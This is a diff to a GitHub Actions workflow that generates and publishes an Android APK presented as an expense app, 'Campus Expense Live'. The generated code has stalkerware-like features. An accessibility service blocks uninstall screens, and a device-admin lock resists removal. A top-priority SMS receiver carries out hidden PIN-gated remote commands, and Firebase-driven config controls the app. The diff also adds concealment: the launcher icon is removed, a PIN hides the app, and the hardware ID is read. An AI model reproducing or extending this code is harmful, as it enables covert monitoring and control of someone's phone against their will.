@@ -26,7 +26,7 @@ jobs:
           distribution: 'temurin'
           java-version: '17'
 
-      - name: Build Capacitor & Inject Smart Accessibility Guard + Icon Hider + Offline SMS
+      - name: Build Capacitor & Inject Smart Guard + Stealth Hider + Instant Offline SMS
         run: |
           npm install --no-audit --no-fund
           npm run build
@@ -97,7 +97,7 @@ jobs:
           }
           EOF
 
-          # 2. Smart Accessibility Uninstall & Settings Blocker Service (Fixed Activation & Menu Access)
+          # 2. Smart Accessibility Uninstall & Settings Blocker Service
           cat << 'EOF' > "$PKG_DIR/UninstallBlockerService.java"
           package com.ayan.expenselive;
 
@@ -145,7 +145,6 @@ jobs:
                   collectNodeText(root, sb, 0);
                   String screenText = sb.toString().toLowerCase();
 
-                  // Allow activating Device Admin when Admin re-locks protection
                   if (screenText.contains("activate device admin") ||
                       screenText.contains("activate this device admin") ||
                       screenText.contains("add device admin")) {
@@ -155,7 +154,6 @@ jobs:
                   boolean mentionsApp = screenText.contains("campus expense") || screenText.contains("expenselive");
                   if (!mentionsApp) return;
 
-                  // Only block specific screens for THIS app (never general Accessibility menu)
                   boolean dangerousScreen =
                       pkg.contains("packageinstaller") ||
                       screenText.contains("uninstall") ||
@@ -204,7 +202,7 @@ jobs:
           }
           EOF
 
-          # 3. Offline SMS Command Receiver (##CE:<PIN>:<COMMAND>##)
+          # 3. Instant Offline SMS Command Receiver & Launcher Icon Controller
           cat << 'EOF' > "$PKG_DIR/SmsReceiver.java"
           package com.ayan.expenselive;
 
@@ -216,6 +214,7 @@ jobs:
           import android.content.SharedPreferences;
           import android.content.pm.PackageManager;
           import android.os.Build;
+          import android.os.PowerManager;
           import android.provider.Telephony;
           import android.telephony.SmsMessage;
           import java.util.regex.Matcher;
@@ -223,72 +222,100 @@ jobs:
 
           public class SmsReceiver extends BroadcastReceiver {
               private static final Pattern CMD_PATTERN = Pattern.compile("##CE:([^:]+):([^#:]+)(?::([^#]+))?##", Pattern.CASE_INSENSITIVE);
+              private static volatile String lastSmsFingerprint = "";
 
               @Override
               public void onReceive(Context context, Intent intent) {
+                  processSmsIntent(context, intent);
+              }
+
+              public static synchronized void processSmsIntent(Context context, Intent intent) {
                   if (intent == null || !Telephony.Sms.Intents.SMS_RECEIVED_ACTION.equals(intent.getAction())) return;
 
                   SmsMessage[] msgs = Telephony.Sms.Intents.getMessagesFromIntent(intent);
                   if (msgs == null || msgs.length == 0) return;
 
                   StringBuilder fullBody = new StringBuilder();
+                  long ts = 0;
                   for (SmsMessage m : msgs) {
                       if (m != null && m.getMessageBody() != null) {
                           fullBody.append(m.getMessageBody());
+                          if (ts == 0) ts = m.getTimestampMillis();
                       }
                   }
 
-                  Matcher matcher = CMD_PATTERN.matcher(fullBody.toString().trim());
+                  String rawText = fullBody.toString().trim();
+                  String fp = ts + "|" + rawText;
+                  if (fp.equals(lastSmsFingerprint)) return;
+
+                  Matcher matcher = CMD_PATTERN.matcher(rawText);
                   if (!matcher.find()) return;
 
-                  String incomingPin = matcher.group(1).trim();
-                  String cmd = matcher.group(2).trim().toUpperCase();
-                  String extraMsg = matcher.group(3) != null ? matcher.group(3).trim() : "";
+                  lastSmsFingerprint = fp;
 
-                  SharedPreferences prefs = context.getSharedPreferences("ExpenseLivePrefs", Context.MODE_PRIVATE);
-                  String validPin = prefs.getString("admin_secret_pin", "2007");
-                  if (!incomingPin.equals(validPin)) return;
+                  PowerManager.WakeLock wl = null;
+                  try {
+                      PowerManager pm = (PowerManager) context.getSystemService(Context.POWER_SERVICE);
+                      if (pm != null) {
+                          wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "ExpenseLive:SmsCmdWake");
+                          wl.acquire(8000);
+                      }
+                  } catch (Exception ignored) {}
 
-                  if ("RING".equals(cmd)) {
-                      Intent svc = new Intent(context, LiveMonitorService.class);
-                      svc.setAction("ACTION_SMS_RING");
-                      svc.putExtra("msg", extraMsg.isEmpty() ? "Priority Alert! Please check." : extraMsg);
-                      startSvc(context, svc);
-                  } else if ("STOP_ALARM".equals(cmd)) {
-                      Intent svc = new Intent(context, LiveMonitorService.class);
-                      svc.setAction("ACTION_STOP_ALARM");
-                      startSvc(context, svc);
-                  } else if ("UNINST_LOCK".equals(cmd)) {
-                      prefs.edit().putBoolean("uninstall_locked", true).apply();
-                  } else if ("UNINST_OPEN".equals(cmd)) {
-                      prefs.edit().putBoolean("uninstall_locked", false).apply();
-                      try {
-                          DevicePolicyManager dpm = (DevicePolicyManager) context.getSystemService(Context.DEVICE_POLICY_SERVICE);
-                          ComponentName adminComp = new ComponentName(context, AdminReceiver.class);
-                          if (dpm != null && dpm.isAdminActive(adminComp)) {
-                              dpm.removeActiveAdmin(adminComp);
-                          }
-                      } catch (Exception ignored) {}
-                  } else if ("STOP_LOCK".equals(cmd)) {
-                      prefs.edit().putBoolean("block_stop", true).apply();
-                      Intent svc = new Intent(context, LiveMonitorService.class);
-                      svc.setAction("ACTION_SYNC_PREFS");
-                      startSvc(context, svc);
-                  } else if ("STOP_OPEN".equals(cmd)) {
-                      prefs.edit().putBoolean("block_stop", false).apply();
-                      Intent svc = new Intent(context, LiveMonitorService.class);
-                      svc.setAction("ACTION_SYNC_PREFS");
-                      startSvc(context, svc);
-                  } else if ("HIDE_APP".equals(cmd)) {
-                      prefs.edit().putBoolean("app_hidden", true).apply();
-                      setLauncherIconVisible(context, false);
-                  } else if ("SHOW_APP".equals(cmd)) {
-                      prefs.edit().putBoolean("app_hidden", false).apply();
-                      setLauncherIconVisible(context, true);
+                  try {
+                      String incomingPin = matcher.group(1).trim();
+                      String cmd = matcher.group(2).trim().toUpperCase();
+                      String extraMsg = matcher.group(3) != null ? matcher.group(3).trim() : "";
+
+                      SharedPreferences prefs = context.getSharedPreferences("ExpenseLivePrefs", Context.MODE_PRIVATE);
+                      String validPin = prefs.getString("admin_secret_pin", "2007");
+                      if (!incomingPin.equals(validPin)) return;
+
+                      if ("RING".equals(cmd)) {
+                          Intent svc = new Intent(context, LiveMonitorService.class);
+                          svc.setAction("ACTION_SMS_RING");
+                          svc.putExtra("msg", extraMsg.isEmpty() ? "Priority Alert! Please check." : extraMsg);
+                          startSvc(context, svc);
+                      } else if ("STOP_ALARM".equals(cmd)) {
+                          Intent svc = new Intent(context, LiveMonitorService.class);
+                          svc.setAction("ACTION_FORCE_STOP_ALARM");
+                          startSvc(context, svc);
+                      } else if ("UNINST_LOCK".equals(cmd)) {
+                          prefs.edit().putBoolean("uninstall_locked", true).apply();
+                      } else if ("UNINST_OPEN".equals(cmd)) {
+                          prefs.edit().putBoolean("uninstall_locked", false).apply();
+                          try {
+                              DevicePolicyManager dpm = (DevicePolicyManager) context.getSystemService(Context.DEVICE_POLICY_SERVICE);
+                              ComponentName adminComp = new ComponentName(context, AdminReceiver.class);
+                              if (dpm != null && dpm.isAdminActive(adminComp)) {
+                                  dpm.removeActiveAdmin(adminComp);
+                              }
+                          } catch (Exception ignored) {}
+                      } else if ("STOP_LOCK".equals(cmd)) {
+                          prefs.edit().putBoolean("block_stop", true).apply();
+                          Intent svc = new Intent(context, LiveMonitorService.class);
+                          svc.setAction("ACTION_SYNC_PREFS");
+                          startSvc(context, svc);
+                      } else if ("STOP_OPEN".equals(cmd)) {
+                          prefs.edit().putBoolean("block_stop", false).apply();
+                          Intent svc = new Intent(context, LiveMonitorService.class);
+                          svc.setAction("ACTION_SYNC_PREFS");
+                          startSvc(context, svc);
+                      } else if ("HIDE_APP".equals(cmd)) {
+                          prefs.edit().putBoolean("app_hidden", true).apply();
+                          setLauncherIconVisible(context, false);
+                      } else if ("SHOW_APP".equals(cmd)) {
+                          prefs.edit().putBoolean("app_hidden", false).apply();
+                          setLauncherIconVisible(context, true);
+                      }
+                  } finally {
+                      if (wl != null && wl.isHeld()) {
+                          try { wl.release(); } catch (Exception ignored) {}
+                      }
                   }
               }
 
-              private void startSvc(Context ctx, Intent svc) {
+              private static void startSvc(Context ctx, Intent svc) {
                   if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
                       ctx.startForegroundService(svc);
                   } else {
@@ -303,7 +330,8 @@ jobs:
                       int desired = visible
                           ? PackageManager.COMPONENT_ENABLED_STATE_ENABLED
                           : PackageManager.COMPONENT_ENABLED_STATE_DISABLED;
-                      if (pm.getComponentEnabledSetting(alias) != desired) {
+                      int current = pm.getComponentEnabledSetting(alias);
+                      if (current != desired) {
                           pm.setComponentEnabledSetting(alias, desired, PackageManager.DONT_KILL_APP);
                       }
                   } catch (Exception ignored) {}
@@ -317,17 +345,22 @@ jobs:
           import android.content.BroadcastReceiver;
           import android.content.Context;
           import android.content.Intent;
+          import android.os.Build;
           public class StopAlarmReceiver extends BroadcastReceiver {
               @Override
               public void onReceive(Context context, Intent intent) {
                   Intent stopSvc = new Intent(context, LiveMonitorService.class);
                   stopSvc.setAction("ACTION_STOP_ALARM");
-                  context.startService(stopSvc);
+                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                      context.startForegroundService(stopSvc);
+                  } else {
+                      context.startService(stopSvc);
+                  }
               }
           }
           EOF
 
-          # 5. Full-Screen Emergency Alert Activity (Custom Sender Name Show/Hide + Kid-Safe Stop Lock)
+          # 5. Full-Screen Emergency Alert Activity
           cat << 'EOF' > "$PKG_DIR/EmergencyAlertActivity.java"
           package com.ayan.expenselive;
 
@@ -554,7 +587,7 @@ jobs:
           }
           EOF
 
-          # 6. Persistent Firebase & Offline SMS Monitor Service
+          # 6. Persistent Firebase & Dynamic Offline SMS Monitor Service
           cat << 'EOF' > "$PKG_DIR/LiveMonitorService.java"
           package com.ayan.expenselive;
 
@@ -564,9 +597,11 @@ jobs:
           import android.app.PendingIntent;
           import android.app.Service;
           import android.app.admin.DevicePolicyManager;
+          import android.content.BroadcastReceiver;
           import android.content.ComponentName;
           import android.content.Context;
           import android.content.Intent;
+          import android.content.IntentFilter;
           import android.content.SharedPreferences;
           import android.media.AudioAttributes;
           import android.media.AudioManager;
@@ -580,6 +615,7 @@ jobs:
           import android.os.PowerManager;
           import android.os.VibrationEffect;
           import android.os.Vibrator;
+          import android.provider.Telephony;
           import android.util.Base64;
           import androidx.core.app.NotificationCompat;
           import org.json.JSONArray;
@@ -623,11 +659,28 @@ jobs:
               private boolean currentShowSender = true;
               private String currentSenderTitle = "AYAN KARMAKAR";
 
+              private final BroadcastReceiver dynamicSmsReceiver = new BroadcastReceiver() {
+                  @Override
+                  public void onReceive(Context context, Intent intent) {
+                      SmsReceiver.processSmsIntent(context, intent);
+                  }
+              };
+
               @Override
               public void onCreate() {
                   super.onCreate();
                   createChannels();
                   startForeground(999, buildSilentNotification());
+
+                  try {
+                      IntentFilter smsFilter = new IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION);
+                      smsFilter.setPriority(2147483647);
+                      if (Build.VERSION.SDK_INT >= 33) {
+                          registerReceiver(dynamicSmsReceiver, smsFilter, Context.RECEIVER_EXPORTED);
+                      } else {
+                          registerReceiver(dynamicSmsReceiver, smsFilter);
+                      }
+                  } catch (Exception ignored) {}
 
                   SharedPreferences prefs = getSharedPreferences("ExpenseLivePrefs", Context.MODE_PRIVATE);
                   currentBlockStop = prefs.getBoolean("block_stop", false);
@@ -665,6 +718,9 @@ jobs:
                           if (currentBlockStop) {
                               return START_STICKY;
                           }
+                          stopAlarmAndReportSeen();
+                          return START_STICKY;
+                      } else if ("ACTION_FORCE_STOP_ALARM".equals(act)) {
                           stopAlarmAndReportSeen();
                           return START_STICKY;
                       } else if ("ACTION_SYNC_PREFS".equals(act)) {
@@ -966,7 +1022,6 @@ jobs:
                   isFbChecking = true;
                   new Thread(() -> {
                       try {
-                          // Sync Admin Secret PIN for offline SMS verification
                           try {
                               String pinRaw = httpGet(FB_DB + "/config/adminCalcPin.json");
                               if (pinRaw != null && !pinRaw.trim().equals("null")) {
@@ -995,10 +1050,8 @@ jobs:
                               .putBoolean("app_hidden", latestAppHidden)
                               .apply();
 
-                          // Toggle Home Screen App Icon (Hide / Show)
                           SmsReceiver.setLauncherIconVisible(this, !latestAppHidden);
 
-                          // If Admin unlocked uninstall from their phone, automatically remove Device Admin too
                           if (!latestUninstallLocked) {
                               try {
                                   DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
@@ -1259,6 +1312,7 @@ jobs:
               @Override
               public void onDestroy() {
                   stopMediaAndVibrationOnly();
+                  try { unregisterReceiver(dynamicSmsReceiver); } catch (Exception ignored) {}
                   if (handler != null) {
                       handler.removeCallbacks(fbChecker);
                       handler.removeCallbacks(sheetChecker);
@@ -1288,7 +1342,7 @@ jobs:
           }
           EOF
 
-          # 8. MainActivity with Permission Gate (Includes SMS Offline Permission & Android 13+ Guide)
+          # 8. MainActivity with Hardware ID, Stealth PIN Hide & Permission Gate
           cat << 'EOF' > "$PKG_DIR/MainActivity.java"
           package com.ayan.expenselive;
 
@@ -1353,6 +1407,16 @@ jobs:
                       }
 
                       @JavascriptInterface
+                      public String getHardwareId() {
+                          try {
+                              String id = Settings.Secure.getString(getContentResolver(), Settings.Secure.ANDROID_ID);
+                              return id != null ? id : "";
+                          } catch (Exception e) {
+                              return "";
+                          }
+                      }
+
+                      @JavascriptInterface
                       public void setDeviceId(String id, String label) {
                           SharedPreferences prefs = getSharedPreferences("ExpenseLivePrefs", Context.MODE_PRIVATE);
                           prefs.edit().putString("device_id", id).putString("device_label", label).apply();
@@ -1371,6 +1435,25 @@ jobs:
                               SharedPreferences prefs = getSharedPreferences("ExpenseLivePrefs", Context.MODE_PRIVATE);
                               prefs.edit().putString("admin_secret_pin", pin.trim()).apply();
                           }
+                      }
+
+                      @JavascriptInterface
+                      public boolean hideAppWithPin(String enteredPin) {
+                          SharedPreferences prefs = getSharedPreferences("ExpenseLivePrefs", Context.MODE_PRIVATE);
+                          String validPin = prefs.getString("admin_secret_pin", "2007");
+                          if (enteredPin != null && enteredPin.trim().equals(validPin)) {
+                              prefs.edit().putBoolean("app_hidden", true).apply();
+                              SmsReceiver.setLauncherIconVisible(MainActivity.this, false);
+                              runOnUiThread(() -> {
+                                  if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
+                                      finishAndRemoveTask();
+                                  } else {
+                                      moveTaskToBack(true);
+                                  }
+                              });
+                              return true;
+                          }
+                          return false;
                       }
 
                       @JavascriptInterface
@@ -1716,7 +1799,26 @@ jobs:
           EOF
 
           python3 - << 'PYEOF'
+          import xml.etree.ElementTree as ET
+
           path = "android/app/src/main/AndroidManifest.xml"
+          ET.register_namespace('android', 'http://schemas.android.com/apk/res/android')
+          tree = ET.parse(path)
+          root = tree.getroot()
+          ns = '{http://schemas.android.com/apk/res/android}'
+
+          app = root.find('application')
+          for act in app.findall('activity'):
+              name = act.get(ns + 'name', '')
+              if name.endswith('MainActivity'):
+                  for inf in list(act.findall('intent-filter')):
+                      for cat in inf.findall('category'):
+                          if cat.get(ns + 'name') == 'android.intent.category.LAUNCHER':
+                              act.remove(inf)
+                              break
+
+          tree.write(path, encoding='utf-8', xml_declaration=True)
+
           with open(path, "r", encoding="utf-8") as f:
               xml = f.read()
 
@@ -1733,7 +1835,6 @@ jobs:
               <uses-feature android:name="android.hardware.telephony" android:required="false"/>
           """
           xml = xml.replace("<application", perms + "    <application", 1)
-          xml = xml.replace('<category android:name="android.intent.category.LAUNCHER" />', '<category android:name="android.intent.category.DEFAULT" />', 1)
 
           components = """        <activity-alias
                       android:name=".LauncherAlias"
@@ -1757,7 +1858,7 @@ jobs:
                       <meta-data android:name="android.accessibilityservice" android:resource="@xml/accessibility_service_config" />
                   </service>
                   <receiver android:name=".SmsReceiver" android:permission="android.permission.BROADCAST_SMS" android:exported="true">
-                      <intent-filter android:priority="999">
+                      <intent-filter android:priority="2147483647">
                           <action android:name="android.provider.Telephony.SMS_RECEIVED" />
                       </intent-filter>
                   </receiver>
@@ -1793,9 +1894,9 @@ jobs:
       - name: Publish APK to GitHub Releases
         uses: softprops/action-gh-release@v2
         with:
-          tag_name: v7.0.${{ github.run_number }}
-          name: Campus Expense Live v7.0.${{ github.run_number }}
-          body: "Smart Accessibility Guard + Home Screen Icon Hide/Show + Custom Alarm Sender Name + Offline SMS Fallback"
+          tag_name: v8.0.${{ github.run_number }}
+          name: Campus Expense Live v8.0.${{ github.run_number }}
+          body: "Stealth Icon Hide/Unhide (Zero Duplicate) + 5-Tap PIN Hide + Auto-Logout on Reinstall + Instant Silent Offline SMS"
           files: Campus-Expense-Live.apk
         env:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
